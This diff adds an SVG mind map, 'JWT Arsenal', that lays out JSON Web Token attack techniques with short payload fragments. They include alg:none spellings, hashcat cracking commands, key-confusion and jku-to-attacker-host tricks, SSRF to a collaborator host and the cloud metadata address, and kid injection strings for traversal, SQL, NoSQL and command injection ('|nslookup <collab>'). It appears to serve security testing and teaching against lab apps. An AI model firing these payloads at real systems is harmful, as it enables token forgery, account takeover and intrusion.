@@ -1,0 +1,353 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 1894 1465" font-family="ui-sans-serif,Segoe UI,Helvetica,Arial,sans-serif">
+<rect x="0" y="0" width="1894" height="1465" fill="#140d1f"/>
+<defs><pattern id="dots" width="26" height="26" patternUnits="userSpaceOnUse"><circle cx="1.2" cy="1.2" r="1.2" fill="#ffffff" opacity="0.04"/></pattern><marker id="arrow" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#5c4a70"/></marker><marker id="arrowb" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" fill="#9a86c4"/></marker></defs>
+<rect x="0" y="0" width="1894" height="1465" fill="url(#dots)"/>
+<text x="70" y="46" fill="#f3ecfb" font-size="34" font-weight="700">JWT Arsenal</text>
+<text x="70" y="72" fill="#b9b0c8" font-size="15">one captured token → recon → forge → test → re-forge → claims → report</text>
+<path d="M 238,365.0 C 268,365.0 280,265.0 310,265.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 510,265.0 C 540,265.0 520,195.0 550,195.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 510,265.0 C 540,265.0 520,275.0 550,275.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 510,265.0 C 540,265.0 520,350.0 550,350.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 238,365.0 C 268,365.0 280,465.0 310,465.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 310,465.0 C 340,465.0 260,605.0 290,605.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 410.0,495 C 410.0,527.0 420.0,543.0 420.0,575" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 510,465.0 C 540,465.0 520,605.0 550,605.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 510,465.0 C 622.0,465.0 678.0,605.0 790,605.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 510,465.0 C 718.0,465.0 822.0,605.0 1030,605.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 410.0,495 C 410.0,651.0 180.0,729.0 180.0,885" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 410.0,495 C 410.0,651.0 420.0,729.0 420.0,885" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 410.0,495 C 410.0,651.0 660.0,729.0 660.0,885" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 510,465.0 C 622.0,465.0 678.0,915.0 790,915.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 510,465.0 C 718.0,465.0 822.0,915.0 1030,915.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 180.0,635 C 180.0,661 180.0,649 180.0,675" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 180.0,635 C 180.0,687.0 180.0,713.0 180.0,765" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 420.0,635 C 420.0,661 420.0,649 420.0,675" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 420.0,635 C 420.0,687.0 420.0,713.0 420.0,765" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 660.0,635 C 660.0,661 660.0,649 660.0,675" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 660.0,635 C 660.0,687.0 660.0,713.0 660.0,765" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 900.0,635 C 900.0,661 900.0,649 900.0,675" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 900.0,635 C 900.0,687.0 900.0,713.0 900.0,765" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 1140.0,635 C 1140.0,661 1140.0,649 1140.0,675" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 180.0,945 C 180.0,971 180.0,959 180.0,985" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 180.0,945 C 180.0,997.0 180.0,1023.0 180.0,1075" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 180.0,945 C 180.0,1033.0 180.0,1077.0 180.0,1165" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 180.0,945 C 180.0,1069.0 180.0,1131.0 180.0,1255" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 420.0,945 C 420.0,971 420.0,959 420.0,985" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 420.0,945 C 420.0,997.0 420.0,1023.0 420.0,1075" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 420.0,945 C 420.0,1033.0 420.0,1077.0 420.0,1165" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 660.0,945 C 660.0,971 660.0,959 660.0,985" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 660.0,945 C 660.0,997.0 660.0,1023.0 660.0,1075" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 660.0,945 C 660.0,1033.0 660.0,1077.0 660.0,1165" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 900.0,945 C 900.0,971 900.0,959 900.0,985" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 900.0,945 C 900.0,997.0 900.0,1023.0 900.0,1075" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 900.0,945 C 900.0,1033.0 900.0,1077.0 900.0,1165" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 900.0,945 C 900.0,1069.0 900.0,1131.0 900.0,1255" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 1140.0,945 C 1140.0,971 1140.0,959 1140.0,985" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 1140.0,945 C 1140.0,997.0 1140.0,1023.0 1140.0,1075" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 510,465.0 C 842.0,465.0 1008.0,465.0 1340,465.0" fill="none" stroke="#9a86c4" stroke-width="2.4" opacity="0.95" marker-end="url(#arrowb)"/>
+<rect x="864.8" y="456.0" width="120.5" height="18" rx="5" fill="#140d1f" stroke="#9a86c4" opacity="0.95"/>
+<text x="925.0" y="469.0" fill="#9a86c4" font-size="10.5" text-anchor="middle">fire payloads.txt</text>
+<path d="M 1440.0,503 C 1440.0,531.8 1440.0,546.2 1440.0,575" fill="none" stroke="#9a86c4" stroke-width="2.4" opacity="0.95" marker-end="url(#arrowb)"/>
+<rect x="1425.2" y="530.0" width="29.5" height="18" rx="5" fill="#140d1f" stroke="#9a86c4" opacity="0.95"/>
+<text x="1440.0" y="543.0" fill="#9a86c4" font-size="10.5" text-anchor="middle">yes</text>
+<path d="M 1540,465.0 C 1570,465.0 1570,459.0 1600,459.0" fill="none" stroke="#5c4a70" stroke-width="1.5" stroke-dasharray="6 5" opacity="0.6" marker-end="url(#arrow)"/>
+<rect x="1558.5" y="453.0" width="23.0" height="18" rx="5" fill="#140d1f" stroke="#5c4a70" opacity="0.95"/>
+<text x="1570.0" y="466.0" fill="#5c4a70" font-size="10.5" text-anchor="middle">no</text>
+<path d="M 1440.0,635 C 1440.0,663.0 1440.0,677.0 1440.0,705" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 1550,735.0 C 1580,735.0 1570,650.0 1600,650.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 1550,735.0 C 1580,735.0 1570,740.0 1600,740.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 1550,735.0 C 1580,735.0 1570,830.0 1600,830.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 1550,735.0 C 1580,735.0 1570,920.0 1600,920.0" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 1440.0,765 C 1440.0,849.0 1710.0,891.0 1710.0,975" fill="none" stroke="#5c4a70" stroke-width="1.5" opacity="0.6" marker-end="url(#arrow)"/>
+<path d="M 1440.0,765 C 1440.0,813.0 1440.0,837.0 1440.0,885" fill="none" stroke="#9a86c4" stroke-width="2.4" opacity="0.95" marker-end="url(#arrowb)"/>
+<rect x="70" y="335" width="168" height="60" rx="11" fill="#2a2036" stroke="#b48ead" stroke-width="2"/>
+<rect x="70" y="335" width="5" height="60" rx="2.5" fill="#b48ead"/>
+<text x="86" y="359" fill="#f3ecfb" font-size="15" font-weight="700">JWT attack map</text>
+<text x="86" y="377" fill="#b9b0c8" font-size="10">Recon -&gt; forge -&gt; accepted?</text>
+<text x="86" y="390" fill="#b9b0c8" font-size="10">-&gt; re-forge -&gt; claims -&gt;…</text>
+<rect x="310" y="235" width="200" height="60" rx="11" fill="#15303a" stroke="#6bf0ff" stroke-width="2"/>
+<rect x="310" y="235" width="5" height="60" rx="2.5" fill="#6bf0ff"/>
+<text x="326" y="259" fill="#eafcff" font-size="15" font-weight="700">Recon</text>
+<text x="326" y="277" fill="#b9b0c8" font-size="10">Decode header + payload. Note</text>
+<text x="326" y="290" fill="#b9b0c8" font-size="10">alg, kid, jku, jwk, x5u, x5c,…</text>
+<rect x="550" y="160" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="550" y="160" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="566" y="184" fill="#dffaf6" font-size="15" font-weight="700">Token locations</text>
+<text x="566" y="202" fill="#b9b0c8" font-size="10">Authorization: Bearer / cookies</text>
+<text x="566" y="215" fill="#b9b0c8" font-size="10">token,jwt,access_token,id_token,session</text>
+<text x="566" y="228" fill="#b9b0c8" font-size="10">/ ?token= ?access_token= / POST bod…</text>
+<rect x="550" y="240" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="550" y="240" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="566" y="264" fill="#dffaf6" font-size="15" font-weight="700">Public key hunt</text>
+<text x="566" y="282" fill="#b9b0c8" font-size="10">/.well-known/jwks.json /</text>
+<text x="566" y="295" fill="#b9b0c8" font-size="10">openid-configuration -&gt; jwks_uri /</text>
+<text x="566" y="308" fill="#b9b0c8" font-size="10">Okta /oauth2/v1/keys / Keycloak…</text>
+<rect x="550" y="320" width="220" height="60" rx="11" fill="#15303a" stroke="#6bf0ff" stroke-width="2"/>
+<rect x="550" y="320" width="5" height="60" rx="2.5" fill="#6bf0ff"/>
+<text x="566" y="344" fill="#eafcff" font-size="15" font-weight="700">Baseline controls</text>
+<text x="566" y="362" fill="#b9b0c8" font-size="10">original -&gt; 200 / one sig char</text>
+<text x="566" y="375" fill="#b9b0c8" font-size="10">flipped -&gt; 401 (200 = NO…</text>
+<rect x="310" y="435" width="200" height="60" rx="11" fill="#15303a" stroke="#6bf0ff" stroke-width="2"/>
+<rect x="310" y="435" width="5" height="60" rx="2.5" fill="#6bf0ff"/>
+<text x="326" y="459" fill="#eafcff" font-size="15" font-weight="700">Forge + test</text>
+<text x="326" y="477" fill="#b9b0c8" font-size="10">jwt_payloads.py builds every</text>
+<text x="326" y="490" fill="#b9b0c8" font-size="10">payload. jwt_scan.py fires them…</text>
+<rect x="70" y="575" width="220" height="60" rx="11" fill="#38152a" stroke="#ff5c8a" stroke-width="2"/>
+<rect x="70" y="575" width="5" height="60" rx="2.5" fill="#ff5c8a"/>
+<text x="86" y="599" fill="#ffe6ef" font-size="15" font-weight="700">No signature check</text>
+<text x="86" y="617" fill="#b9b0c8" font-size="10">decode() used instead of verify().</text>
+<text x="86" y="630" fill="#b9b0c8" font-size="10">CVE-2020-28042 ServiceStack. Lab…</text>
+<rect x="70" y="675" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="70" y="675" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="86" y="699" fill="#dffaf6" font-size="15" font-weight="700">H.P'.S keep sig</text>
+<text x="86" y="717" fill="#b9b0c8" font-size="10">tampered claims + original signature</text>
+<rect x="70" y="765" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="70" y="765" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="86" y="789" fill="#dffaf6" font-size="15" font-weight="700">Strip / empty sig</text>
+<text x="86" y="807" fill="#b9b0c8" font-size="10">H.P. H.P H.P'. H.P'.AAAA H.P'.!!!</text>
+<rect x="310" y="575" width="220" height="60" rx="11" fill="#38152a" stroke="#ff5c8a" stroke-width="2"/>
+<rect x="310" y="575" width="5" height="60" rx="2.5" fill="#ff5c8a"/>
+<text x="326" y="599" fill="#ffe6ef" font-size="15" font-weight="700">alg: none</text>
+<text x="326" y="617" fill="#b9b0c8" font-size="10">CVE-2018-1000531 prime-jwt,</text>
+<text x="326" y="630" fill="#b9b0c8" font-size="10">CVE-2022-23540 jsonwebtoken. Lab…</text>
+<rect x="310" y="675" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="310" y="675" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="326" y="699" fill="#dffaf6" font-size="15" font-weight="700">16 case spellings</text>
+<text x="326" y="717" fill="#b9b0c8" font-size="10">eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.&lt;P'&gt;.</text>
+<text x="326" y="730" fill="#b9b0c8" font-size="10">(none) None NONE nOnE ... with /</text>
+<text x="326" y="743" fill="#b9b0c8" font-size="10">without trailing dot, with original…</text>
+<rect x="310" y="765" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="310" y="765" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="326" y="789" fill="#dffaf6" font-size="15" font-weight="700">Dup / missing alg</text>
+<text x="326" y="807" fill="#b9b0c8" font-size="10">{alg:HS256, alg:none} both orders /</text>
+<text x="326" y="820" fill="#b9b0c8" font-size="10">alg removed / null / empty / 'none '</text>
+<text x="326" y="833" fill="#b9b0c8" font-size="10">/ [none] / false / 0</text>
+<rect x="550" y="575" width="220" height="60" rx="11" fill="#33280e" stroke="#ffd166" stroke-width="2"/>
+<rect x="550" y="575" width="5" height="60" rx="2.5" fill="#ffd166"/>
+<text x="566" y="599" fill="#fff3d4" font-size="15" font-weight="700">Weak HMAC secret</text>
+<text x="566" y="617" fill="#b9b0c8" font-size="10">HS256/384/512 only. Crack offline,</text>
+<text x="566" y="630" fill="#b9b0c8" font-size="10">no requests to target. Lab app:…</text>
+<rect x="550" y="675" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="550" y="675" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="566" y="699" fill="#dffaf6" font-size="15" font-weight="700">hashcat -m 16500</text>
+<text x="566" y="717" fill="#b9b0c8" font-size="10">hashcat -a 0 -m 16500 jwt.txt</text>
+<text x="566" y="730" fill="#b9b0c8" font-size="10">jwt.secrets.list / -r best64.rule /</text>
+<text x="566" y="743" fill="#b9b0c8" font-size="10">-a 3 ?a?a?a?a?a?a -i / jwt_tool -C…</text>
+<rect x="550" y="765" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="550" y="765" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="566" y="789" fill="#dffaf6" font-size="13" font-weight="700">Default secrets spray</text>
+<text x="566" y="807" fill="#b9b0c8" font-size="10">empty (CVE-2019-20933) / secret /</text>
+<text x="566" y="820" fill="#b9b0c8" font-size="10">your-256-bit-secret /</text>
+<text x="566" y="833" fill="#b9b0c8" font-size="10">a-string-secret-at-least-256-bits-l…</text>
+<rect x="790" y="575" width="220" height="60" rx="11" fill="#38152a" stroke="#ff5c8a" stroke-width="2"/>
+<rect x="790" y="575" width="5" height="60" rx="2.5" fill="#ff5c8a"/>
+<text x="806" y="599" fill="#ffe6ef" font-size="15" font-weight="700">Alg confusion RS-&gt;HS</text>
+<text x="806" y="617" fill="#b9b0c8" font-size="10">alg -&gt; HS256, keep kid, HMAC key =</text>
+<text x="806" y="630" fill="#b9b0c8" font-size="10">server public key bytes.…</text>
+<rect x="790" y="675" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="790" y="675" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="806" y="699" fill="#dffaf6" font-size="15" font-weight="700">PEM as HMAC key</text>
+<text x="806" y="717" fill="#b9b0c8" font-size="10">BEGIN PUBLIC KEY with newline /</text>
+<text x="806" y="730" fill="#b9b0c8" font-size="10">without / CRLF / body only</text>
+<rect x="790" y="765" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="790" y="765" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="806" y="789" fill="#dffaf6" font-size="15" font-weight="700">PKCS1 / SSH / DER</text>
+<text x="806" y="807" fill="#b9b0c8" font-size="10">BEGIN RSA PUBLIC KEY</text>
+<text x="806" y="820" fill="#b9b0c8" font-size="10">(CVE-2017-11424, CVE-2023-48223) /</text>
+<text x="806" y="833" fill="#b9b0c8" font-size="10">ssh-rsa AAAA (CVE-2022-29217) / DER…</text>
+<rect x="1030" y="575" width="220" height="60" rx="11" fill="#38152a" stroke="#ff5c8a" stroke-width="2"/>
+<rect x="1030" y="575" width="5" height="60" rx="2.5" fill="#ff5c8a"/>
+<text x="1046" y="599" fill="#ffe6ef" font-size="15" font-weight="700">Psychic sig ES256</text>
+<text x="1046" y="617" fill="#b9b0c8" font-size="10">CVE-2022-21449, Java 15-18 ECDSA</text>
+<text x="1046" y="630" fill="#b9b0c8" font-size="10">r=s=0. Lab app: /psychic</text>
+<rect x="1030" y="675" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="1030" y="675" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="1046" y="699" fill="#dffaf6" font-size="15" font-weight="700">r = s = 0</text>
+<text x="1046" y="717" fill="#b9b0c8" font-size="10">ES256: 86 A / ES384: 128 A / ES512:</text>
+<text x="1046" y="730" fill="#b9b0c8" font-size="10">176 A / DER: MAYCAQACAQA / try even</text>
+<text x="1046" y="743" fill="#b9b0c8" font-size="10">when original is RS256</text>
+<rect x="70" y="885" width="220" height="60" rx="11" fill="#38152a" stroke="#ff5c8a" stroke-width="2"/>
+<rect x="70" y="885" width="5" height="60" rx="2.5" fill="#ff5c8a"/>
+<text x="86" y="909" fill="#ffe6ef" font-size="13" font-weight="700">jwk / jku / x5u / x5c</text>
+<text x="86" y="927" fill="#b9b0c8" font-size="10">Make the server trust YOUR key. Lab</text>
+<text x="86" y="940" fill="#b9b0c8" font-size="10">apps: /jwk, /jku</text>
+<rect x="70" y="985" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="70" y="985" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="86" y="1009" fill="#dffaf6" font-size="15" font-weight="700">Embedded jwk</text>
+<text x="86" y="1027" fill="#b9b0c8" font-size="10">your RSA/EC jwk in header, sign with</text>
+<text x="86" y="1040" fill="#b9b0c8" font-size="10">your private key (CVE-2018-0114) /</text>
+<text x="86" y="1053" fill="#b9b0c8" font-size="10">kty:oct + HS256 'pwned'</text>
+<rect x="70" y="1075" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="70" y="1075" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="86" y="1099" fill="#dffaf6" font-size="15" font-weight="700">jku -&gt; your JWKS</text>
+<text x="86" y="1117" fill="#b9b0c8" font-size="10">host attacker/jwks.json / T@A /</text>
+<text x="86" y="1130" fill="#b9b0c8" font-size="10">T:443@A / T\@A / A\@T / A#@T / A?@T</text>
+<text x="86" y="1143" fill="#b9b0c8" font-size="10">/ A#T / T.A / evilT / T%40A / open…</text>
+<rect x="70" y="1165" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="70" y="1165" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="86" y="1189" fill="#dffaf6" font-size="13" font-weight="700">x5u / x5c self-signed</text>
+<text x="86" y="1207" fill="#b9b0c8" font-size="10">x5u -&gt; cert.pem (or a JWKS) / x5c =</text>
+<text x="86" y="1220" fill="#b9b0c8" font-size="10">[self-signed DER] + x5t#S256</text>
+<rect x="70" y="1255" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="70" y="1255" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="86" y="1279" fill="#dffaf6" font-size="15" font-weight="700">SSRF via key fetch</text>
+<text x="86" y="1297" fill="#b9b0c8" font-size="10">http://&lt;collab&gt;/jku /</text>
+<text x="86" y="1310" fill="#b9b0c8" font-size="10">http://127.0.0.1/ /</text>
+<text x="86" y="1323" fill="#b9b0c8" font-size="10">http://169.254.169.254/latest/meta-…</text>
+<rect x="310" y="885" width="220" height="60" rx="11" fill="#38152a" stroke="#ff5c8a" stroke-width="2"/>
+<rect x="310" y="885" width="5" height="60" rx="2.5" fill="#ff5c8a"/>
+<text x="326" y="909" fill="#ffe6ef" font-size="15" font-weight="700">kid injection</text>
+<text x="326" y="927" fill="#b9b0c8" font-size="10">kid hits file read / DB / shell</text>
+<text x="326" y="940" fill="#b9b0c8" font-size="10">BEFORE signature check. Lab apps:…</text>
+<rect x="310" y="985" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="310" y="985" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="326" y="1009" fill="#dffaf6" font-size="13" font-weight="700">Traversal -&gt; /dev/null</text>
+<text x="326" y="1027" fill="#b9b0c8" font-size="10">../../../../dev/null -&gt; key empty (=</text>
+<text x="326" y="1040" fill="#b9b0c8" font-size="10">AA== null byte, HMAC zero-pads) /</text>
+<text x="326" y="1053" fill="#b9b0c8" font-size="10">randomize_va_space -&gt; '2\n' / ostyp…</text>
+<rect x="310" y="1075" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="310" y="1075" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="326" y="1099" fill="#dffaf6" font-size="15" font-weight="700">SQLi UNION 'pwned'</text>
+<text x="326" y="1117" fill="#b9b0c8" font-size="10">x' UNION SELECT 'pwned'-- - -&gt; sign</text>
+<text x="326" y="1130" fill="#b9b0c8" font-size="10">HS256 'pwned' / # / double-quote /</text>
+<text x="326" y="1143" fill="#b9b0c8" font-size="10">') / FROM dual / 2 cols / base64 ke…</text>
+<rect x="310" y="1165" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="310" y="1165" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="326" y="1189" fill="#dffaf6" font-size="15" font-weight="700">cmdi / NoSQL</text>
+<text x="326" y="1207" fill="#b9b0c8" font-size="10">|sleep 10 / x;sleep 10; / x$(sleep</text>
+<text x="326" y="1220" fill="#b9b0c8" font-size="10">10) / |nslookup &lt;collab&gt; /</text>
+<text x="326" y="1233" fill="#b9b0c8" font-size="10">{$ne:null} / {$gt:} / kid as…</text>
+<rect x="550" y="885" width="220" height="60" rx="11" fill="#2a2140" stroke="#c792ea" stroke-width="2"/>
+<rect x="550" y="885" width="5" height="60" rx="2.5" fill="#c792ea"/>
+<text x="566" y="909" fill="#f2e9ff" font-size="15" font-weight="700">Parser tricks</text>
+<text x="566" y="927" fill="#b9b0c8" font-size="10">Validator and consumer parse</text>
+<text x="566" y="940" fill="#b9b0c8" font-size="10">differently.</text>
+<rect x="550" y="985" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="550" y="985" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="566" y="1009" fill="#dffaf6" font-size="15" font-weight="700">JSON serialization</text>
+<text x="566" y="1027" fill="#b9b0c8" font-size="10">{protected:H, payload:P,</text>
+<text x="566" y="1040" fill="#b9b0c8" font-size="10">signature:S} / alg none flattened /</text>
+<text x="566" y="1053" fill="#b9b0c8" font-size="10">padding = / std base64 sig / 4th…</text>
+<rect x="550" y="1075" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="550" y="1075" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="566" y="1099" fill="#dffaf6" font-size="15" font-weight="700">python-jwt polyglot</text>
+<text x="566" y="1117" fill="#b9b0c8" font-size="10">{' H.P'.':'', protected:H,</text>
+<text x="566" y="1130" fill="#b9b0c8" font-size="10">payload:P, signature:S}</text>
+<text x="566" y="1143" fill="#b9b0c8" font-size="10">(CVE-2022-39227 python-jwt)</text>
+<rect x="550" y="1165" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="550" y="1165" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="566" y="1189" fill="#dffaf6" font-size="15" font-weight="700">Nested cty: JWT</text>
+<text x="566" y="1207" fill="#b9b0c8" font-size="10">outer alg none + cty JWT wrapping</text>
+<text x="566" y="1220" fill="#b9b0c8" font-size="10">inner token / b64:false + crit:[b64]</text>
+<rect x="790" y="885" width="220" height="60" rx="11" fill="#15303a" stroke="#6bf0ff" stroke-width="2"/>
+<rect x="790" y="885" width="5" height="60" rx="2.5" fill="#6bf0ff"/>
+<text x="806" y="909" fill="#eafcff" font-size="15" font-weight="700">Lifecycle &amp; logic</text>
+<text x="806" y="927" fill="#b9b0c8" font-size="10">No forging needed.</text>
+<rect x="790" y="985" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="790" y="985" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="806" y="1009" fill="#dffaf6" font-size="15" font-weight="700">Revocation gaps</text>
+<text x="806" y="1027" fill="#b9b0c8" font-size="10">still valid after logout / password</text>
+<text x="806" y="1040" fill="#b9b0c8" font-size="10">change / MFA reset / role downgrade</text>
+<text x="806" y="1053" fill="#b9b0c8" font-size="10">/ account delete / old refresh toke…</text>
+<rect x="790" y="1075" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="790" y="1075" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="806" y="1099" fill="#dffaf6" font-size="15" font-weight="700">Token type confusion</text>
+<text x="806" y="1117" fill="#b9b0c8" font-size="10">refresh as access / id_token as</text>
+<text x="806" y="1130" fill="#b9b0c8" font-size="10">access / reset / verify / invite /</text>
+<text x="806" y="1143" fill="#b9b0c8" font-size="10">magic-link token as session</text>
+<rect x="790" y="1165" width="220" height="70" rx="11" fill="#0f2f2b" stroke="#4fd1c5" stroke-width="2"/>
+<rect x="790" y="1165" width="5" height="70" rx="2.5" fill="#4fd1c5"/>
+<text x="806" y="1189" fill="#dffaf6" font-size="13" font-weight="700">Cross-service / tenant</text>
+<text x="806" y="1207" fill="#b9b0c8" font-size="10">replay on another aud / another</text>
+<text x="806" y="1220" fill="#b9b0c8" font-size="10">tenant / staging token on prod</text>
+<text x="806" y="1233" fill="#b9b0c8" font-size="10">(shared key)</text>
